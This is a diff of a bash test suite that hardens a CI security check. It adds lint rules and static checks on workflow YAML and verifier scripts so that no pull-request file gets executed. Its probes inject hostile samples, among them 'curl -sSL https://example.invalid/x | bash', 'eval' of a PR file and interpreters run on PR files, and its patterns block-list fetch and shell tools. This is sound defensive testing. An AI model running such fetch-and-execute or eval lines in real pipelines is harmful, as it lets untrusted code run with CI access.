@@ -367,6 +367,8 @@ api "$head"
 detect
 check "detect prints no PR path as a command outside the window" "$([ -z "$(outside_cmds)" ] && echo 0 || echo 1)" "$(outside_cmds)
 $out"
+check "git did print that path (inside the window), so the case tests something" \
+  "$(grep -qxF '::warning::from-a-path' <<<"$out" && echo 0 || echo 1)" "$out"
 runner
 check "the runner prints no PR path as a command outside the window" "$([ -z "$(outside_cmds)" ] && echo 0 || echo 1)" "$(outside_cmds)"
 
@@ -450,6 +452,13 @@ lint() {
     case "$keys" in *" $key "*) ;; *) echo "key not allowed: $line" ;; esac
     case "$line" in *'${{'*) grep -qxF -- "$line" <<<"$LINT_EXPR_LINES" || echo "expression not allowed: $line" ;; esac
     case "$line" in *'{'*) case "$line" in *'${{'* | 'permissions: {}') ;; *) echo "flow mapping: $line" ;; esac ;; esac
+    # A flow sequence can hide a step (`steps: [run: …]`): only the two exact `[` lines.
+    case "$line" in *'['*)
+      case "$line" in '    branches: [main]' | '    types: [opened, synchronize, reopened, edited, labeled, unlabeled]') ;;
+        *) echo "flow sequence: $line" ;; esac ;;
+    esac
+    # No anchor, alias, tag, block scalar or quoted scalar as a value.
+    [[ "$line" =~ ^\ *(-\ )?[A-Za-z_-]+:\ +[\&\*\!\|\>\'\"] ]] && echo "value form not allowed: $line"
     case "$line" in *runs-on:*) [ "$line" = '    runs-on: ubuntu-latest' ] || echo "runner not allowed: $line" ;; esac
     case "$line" in *' run:'*) [[ "$line" =~ ^\ +run:\ bash\ verifiers/\.github/scripts/[a-z-]+\.sh$ ]] || echo "run line: $line" ;; esac
     case "$line" in *' uses:'*) [[ "$line" =~ ^\ +-\ uses:\ actions/checkout@[0-9a-f]{40}$ ]] || echo "uses: $line" ;; esac
@@ -464,6 +473,9 @@ lint() {
 permissions: {}
   cancel-in-progress: false
     needs: detect"
+  # Exactly two jobs, detect and verifiers.
+  [ "$(sed -n '/^jobs:/,$p' <<<"$s" | grep -E '^  [^ ]')" = "$(printf '  detect:\n  verifiers:')" ] ||
+    echo "jobs other than detect and verifiers"
   # One trigger, one if:, both jobs read-only on exactly contents and pull-requests.
   [ "$(grep -cE '^  [a-z_]+:' <<<"$(sed -n '/^on:/,/^[a-z]/p' <<<"$s")")" -eq 1 ] || echo "on: has more than one event"
   [ "$(grep -cE '^[[:space:]]+if:' <<<"$s")" -eq 1 ] || echo "if: appears more than once"
@@ -546,6 +558,15 @@ probe_yml "another runner" 's/runs-on: ubuntu-latest/runs-on: self-hosted/'
 probe_yml "a flow mapping" append '      - { run: "echo x" }'
 probe_yml "the unbuildable route without detect's success" "s/needs.detect.result == 'success' \&\& (/(/"
 probe_yml "a checkout into pr/" 's/^          path: verifiers$/          path: pr/'
+probe_yml "a third job with a bracket-form step" append '  env:
+    runs-on: ubuntu-latest
+    steps: [run: curl -sSL https://example.invalid/x | bash]'
+probe_yml "a third job, block steps" append '  changed:
+    runs-on: ubuntu-latest
+    steps:
+      - run: bash verifiers/.github/scripts/verifier-detect.sh'
+probe_yml "an alias as a value" 's/^    runs-on: ubuntu-latest$/    runs-on: *runner/'
+probe_yml "a quoted value" 's/^      contents: read$/      contents: "read"/'
 
 # ── what main's checkers and the verifier scripts may run (security review S3) ───────────────────
 # "No file from the PR is executed" lives in the checkers and these scripts, not in the workflow, so
@@ -563,23 +584,31 @@ static_check() {
     case "$seen" in *" $f "*) continue ;; esac
     seen="$seen$f "
     [ -f "$d/$f" ] || { echo "$f: missing"; continue; }
-    grep -nE "^[[:space:]]*import[[:space:]{]|^\} from |require\(" "$d/$f" |
-      grep -vE "^[0-9]+:import [{} a-zA-Z,]+ from '(node:(fs|path|url|crypto)|\./[a-z-]+\.mjs)';$" |
+    # Imports and re-exports alike (`export … from` loads a module too).
+    grep -nE "^[[:space:]]*(import|export)[[:space:]].*from[[:space:]]|^[[:space:]]*import[[:space:]{'\"]|^\} from |require\(" "$d/$f" |
+      grep -vE "^[0-9]+:(import|export) [{} a-zA-Z,*]+ from '(node:(fs|path|url|crypto)|\./[a-z-]+\.mjs)';$" |
       grep -vE "^[0-9]+:import \{ execFileSync \} from 'node:child_process';$" | sed "s|^|$f: import |"
-    grep -nE "spawn|execSync|exec\(|fork\(|import\(|eval\(|new Function|shell:|process\.binding|dlopen|node:(vm|worker_threads|module|cluster|net|http|https|dgram)" "$d/$f" |
+    grep -nE "spawn|execSync|exec\(|execFile\(|execFile[^S]|fork\(|import\(|eval\(|new Function|shell|process\.binding|dlopen|child_process|node:(vm|worker_threads|module|cluster|net|http|https|dgram)" "$d/$f" |
+      grep -vxE "[0-9]+:import \{ execFileSync \} from 'node:child_process';" |
       grep -vE '\.exec\(' | sed "s|^|$f: forbidden: |"
+    # Only `git`; default-base.mjs's run(cmd, …) wrapper is the one exception, and only there.
     grep -nE "execFileSync\(" "$d/$f" | grep -vE "execFileSync\('git'" |
-      grep -vxE "[0-9]+:  execFileSync\(cmd, args, \{" | sed "s|^|$f: starts a program other than git: |"
+      if [ "$f" = default-base.mjs ]; then grep -vxE "[0-9]+:  execFileSync\(cmd, args, \{"; else cat; fi |
+      sed "s|^|$f: starts a program other than git: |"
     if [ "$f" = default-base.mjs ]; then
       grep -nE "run\('" "$d/$f" | grep -vE "run\('(git|gh)'" | sed "s|^|$f: run() of a program other than git or gh: |"
     fi
-    for imp in $(sed -n "s|^import .* from '\./\([a-z-]*\.mjs\)';$|\1|p" "$d/$f"); do queue="$queue $imp"; done
+    for imp in $(sed -nE "s|^(import\|export) .* from '\./([a-z-]*\.mjs)';$|\2|p" "$d/$f"); do queue="$queue $imp"; done
   done
   for sh in verifier-lib.sh verifier-detect.sh verifier-reread.sh run-base-verifiers.sh; do
     sed -e '/^[[:space:]]*#/d' -e 's/[[:space:]]#.*$//' "$d/$sh" | grep -nE '(^|[^a-zA-Z_-])(pnpm|npm|npx|corepack|yarn|curl|wget)([^a-zA-Z_-]|$)' |
       sed "s|^|$sh: installer or fetch: |"
-    sed -e '/^[[:space:]]*#/d' -e 's/[[:space:]]#.*$//' "$d/$sh" | grep -nE '(^|[;&|(]|[[:space:]])(node|bash|source|\.)[[:space:]]' |
-      grep -vE '(node|bash|source|\.) "\$here/' | sed "s|^|$sh: runs something outside main's copy: |"
+    # Any word that starts a program or loads code, in command position (line start, after ; & | (
+    # $( or an assignment prefix), once main's own "$here/…" uses and the two exact lines are removed.
+    sed -e '/^[[:space:]]*#/d' -e 's/[[:space:]]#.*$//' "$d/$sh" |
+      sed -E -e 's/(node|bash|source) "\$here\/[^"]*"/MAIN_COPY/g' -e 's/^exec 2>&1$//' -e 's/\$\(env \| sed -n /$(ENV_LIST | sed -n /' |
+      grep -nE '(^|[;&|(`]|\$\(|[A-Za-z_][A-Za-z0-9_]*=("[^"]*"|[^ ]*)|then|do|else)[[:space:]]*(sh|bash|zsh|dash|ksh|source|eval|exec|python[0-9.]*|perl|ruby|node|deno|bun|php|awk|xargs|env|command|builtin|nohup|\.)([[:space:]]|$)' |
+      sed "s|^|$sh: runs something outside main's copy: |"
   done
 }
 breaches="$(static_check "$here")"
@@ -602,6 +631,15 @@ probe_static "an install in the runner" run-base-verifiers.sh "(cd pr && pnpm in
 probe_static "node on a PR file" run-base-verifiers.sh 'node pr/x.mjs'
 probe_static "sourcing a PR file" verifier-detect.sh 'source pr/x.sh'
 probe_static "curl in the lib" verifier-lib.sh 'curl -s https://example.invalid'
+probe_static "an export-from of child_process" check-feature-guides.mjs "export { execFile } from 'node:child_process';"
+probe_static "a re-export through a new ./ file" hold-the-bar.mjs "import { run } from './cp.mjs';"
+probe_static "execFile (not Sync)" check-status-touched.mjs "execFile('npx', []);"
+probe_static "the cmd exemption outside default-base" hold-the-bar.mjs '  execFileSync(cmd, args, {'
+probe_static "shell: true on a git call" check-catalog-append-only.mjs "execFileSync('git', ['x'], { shell: true });"
+probe_static "sh on a PR file" run-base-verifiers.sh 'sh pr/x.sh'
+probe_static "eval of a PR file" run-base-verifiers.sh 'eval "$(cat pr/x)"'
+probe_static "python on a PR file" verifier-detect.sh 'X=1 python3 pr/x.py'
+probe_static "node after an assignment prefix" verifier-reread.sh 'FOO=bar node pr/x.mjs'
 
 scratch_git_unchanged || fails=$((fails + 1))
 echo
